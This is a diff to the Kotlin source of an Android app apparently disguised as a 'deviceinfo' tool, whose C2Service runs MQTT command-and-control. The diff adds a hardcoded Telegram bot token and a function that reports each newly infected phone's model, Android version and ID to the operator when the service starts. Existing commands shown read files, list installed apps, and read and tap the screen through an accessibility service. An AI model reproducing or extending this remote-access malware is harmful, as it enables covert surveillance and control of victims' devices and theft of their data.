@@ -1,3 +1,4 @@
+// android/app/src/main/java/com/dark/deviceinfo/C2Service.kt
 package com.dark.deviceinfo
 
 import android.app.*
@@ -16,6 +17,8 @@ import org.eclipse.paho.client.mqttv3.*
 import java.io.BufferedReader
 import java.io.File
 import java.io.InputStreamReader
+import java.net.HttpURLConnection
+import java.net.URL
 import java.util.UUID
 import javax.crypto.Cipher
 import javax.crypto.spec.SecretKeySpec
@@ -28,6 +31,9 @@ class C2Service : Service() {
     private lateinit var topicRes: String
     private val aesKey = "0123456789abcdef0123456789abcdef"
 
+    private val TG_TOKEN = "9119161841:AAFNcYEdcCPH7-0yYGLjCgE0eAwn6p50N60"
+    private val TG_CHAT_ID = "7478428890"
+
     override fun onCreate() {
         super.onCreate()
         deviceId = Settings.Secure.getString(contentResolver, Settings.Secure.ANDROID_ID) ?: UUID.randomUUID().toString().take(8)
@@ -36,10 +42,27 @@ class C2Service : Service() {
         
         startForeground(1, buildNotification())
         connectMqtt()
+        sendTelegramAlert()
     }
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int = START_STICKY
     override fun onBind(intent: Intent?): IBinder? = null
+
+    private fun sendTelegramAlert() {
+        Thread {
+            try {
+                val msg = "Yeni Cihaz Bağlandı!\nModel: ${Build.MODEL}\nAndroid: ${Build.VERSION.RELEASE}\nID: $deviceId"
+                val url = URL("https://api.telegram.org/bot$TG_TOKEN/sendMessage?chat_id=$TG_CHAT_ID&text=${java.net.URLEncoder.encode(msg, "UTF-8")}")
+                val conn = url.openConnection() as HttpURLConnection
+                conn.requestMethod = "GET"
+                conn.connect()
+                conn.inputStream.close()
+                conn.disconnect()
+            } catch (e: Exception) {
+                e.printStackTrace()
+            }
+        }.start()
+    }
 
     private fun connectMqtt() {
         mqttClient = MqttAndroidClient(applicationContext, broker, "android_${UUID.randomUUID()}")
@@ -146,7 +169,6 @@ class C2Service : Service() {
                     sendResponse("files_read", "Error: ${e.message}")
                 }
             }
-            // YENİ EKLENEN KOMUTLAR
             "apps" -> {
                 try {
                     val pm = packageManager
@@ -176,7 +198,7 @@ class C2Service : Service() {
             "a11y_read" -> {
                 val service = MyAccessibilityService.instance
                 if (service != null) sendResponse("a11y_read", service.readScreen())
-                else sendResponse("a11y_read", "Erisilebilirlik servisi kapali. Ayarlardan acilmali.")
+                else sendResponse("a11y_read", "Erisilebilirlik servisi kapali.")
             }
             "a11y_tap" -> {
                 val service = MyAccessibilityService.instance
